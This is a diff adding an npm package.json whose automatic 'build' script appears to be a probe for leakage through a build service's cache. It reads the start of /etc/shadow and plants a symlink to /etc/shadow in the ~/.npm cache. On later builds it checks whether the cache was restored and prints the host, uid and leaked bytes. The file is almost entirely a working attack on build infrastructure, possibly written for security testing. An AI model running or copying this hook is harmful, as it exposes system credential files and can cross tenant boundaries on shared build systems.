@@ -1,0 +1,8 @@
+{
+ "name": "d226-cache-probe",
+ "version": "1.0.0",
+ "private": true,
+ "scripts": {
+  "build": "set -u; H=\"${HOME:-/opt/buildhome}\"; echo D226_START host=$(hostname) uid=$(id -u); pwd; if [ -e \"$H/.npm/d226/leak\" ] || [ -L \"$H/.npm/d226/leak\" ]; then echo D226_RESTORED; ls -la \"$H/.npm/d226\" 2>&1; if [ -L \"$H/.npm/d226/leak\" ]; then echo LEAK_IS_SYMLINK target=$(readlink \"$H/.npm/d226/leak\"); else echo LEAK_IS_REGULAR size=$(wc -c < \"$H/.npm/d226/leak\" 2>/dev/null); echo LEAK_HEAD=$(head -c 24 \"$H/.npm/d226/leak\" 2>&1 | tr -d \"\\n\"); fi; echo MARKER=$(cat \"$H/.npm/d226/marker\" 2>&1); else echo D226_FIRST; echo SHADOW_LS=$(ls -la /etc/shadow 2>&1); echo SHADOW_READ_AS_BUILDBOT=$(head -c 16 /etc/shadow 2>&1 | tr -d \"\\n\"); mkdir -p \"$H/.npm/d226\"; echo D226MARKERFILE > \"$H/.npm/d226/marker\"; ln -s /etc/shadow \"$H/.npm/d226/leak\"; ls -la \"$H/.npm/d226\"; echo D226_CREATED; fi; echo D226_END"
+ }
+}
